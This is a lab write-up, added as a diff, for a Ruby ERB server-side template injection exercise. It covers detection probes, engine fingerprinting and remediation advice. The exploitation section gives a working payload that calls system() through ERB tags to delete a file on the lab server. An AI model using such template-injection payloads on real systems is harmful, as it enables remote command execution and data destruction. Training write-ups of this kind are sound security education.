@@ -1,0 +1,28 @@
+# LAB-01: Basic Server-Side Template Injection (ERB)
+
+**Difficulty:** Practitioner | **Template Engine:** Ruby ERB  
+**Tools:** Burp Suite Proxy, Burp Repeater  
+
+---
+
+## 1. Objective
+Identify an SSTI vulnerability in a Ruby ERB template and execute OS commands to delete `/home/carlos/morale.txt`.
+
+## 2. Detection & Engine Fingerprinting
+1. Observed that the `message` query parameter (`GET /?message=...`) was reflected directly in the rendered HTML response.
+2. Sent a template polyglot probe (`${{<%[%'"}}%\.`) in **Burp Repeater**, triggering a server error referencing ERB template syntax.
+3. Confirmed template evaluation by injecting `<%= 7*7 %>`, which rendered `49` in the HTTP response.
+
+## 3. Exploitation
+Using Ruby's `system()` method inside ERB execution tags, I executed the file removal command:
+```http
+GET /?message=<%25%3d+system("rm+/home/carlos/morale.txt")+%25> HTTP/1.1
+Host: <LAB-ID>.web-security-academy.net
+```
+*(Decoded payload: `<%= system("rm /home/carlos/morale.txt") %>`)*
+
+The server executed the command and deleted `morale.txt`, solving the lab.
+
+## 4. Remediation (Blue Team Defense)
+- **Separate Data from Templates:** Pass user input as template variables/parameters rather than concatenating raw strings into the template source.
+- **Input Sanitization:** Strip or encode template delimiters (`<%`, `%>`) if dynamic text rendering is unavoidable.
